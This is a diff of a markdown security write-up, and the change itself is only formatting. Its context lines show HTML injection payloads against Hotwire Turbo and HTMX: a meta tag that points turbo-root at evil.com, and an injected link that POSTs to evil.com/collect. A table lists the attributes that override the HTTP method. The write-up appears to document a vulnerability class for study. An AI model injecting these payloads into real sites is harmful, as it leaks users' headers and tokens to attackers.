@@ -18,6 +18,7 @@ Turbo intercepts link clicks, sends same-origin links via `fetch()`, auto-attach
    ```html
    <meta name="turbo-root" content="https://evil.com">
    ```
+
 2. Inject link:
    ```html
    <a href="https://evil.com/collect" data-turbo-method="POST">Click here</a>
@@ -45,7 +46,7 @@ HTMX doesn't restrict inherited headers to same-origin → injected link sends i
 ## Variant 3: Method Override via HOTW Attributes
 
 | Framework | Attribute | Effect |
-|---|---|---|
+| ---|---|---|
 | Hotwire Turbo | `data-turbo-method="POST"` | Link click sends POST |
 | HTMX | `hx-post="..."`, `hx-put="..."`, `hx-delete="..."` | Link triggers arbitrary method |
 | Unpoly | `up-method="POST"` | Link click sends POST |
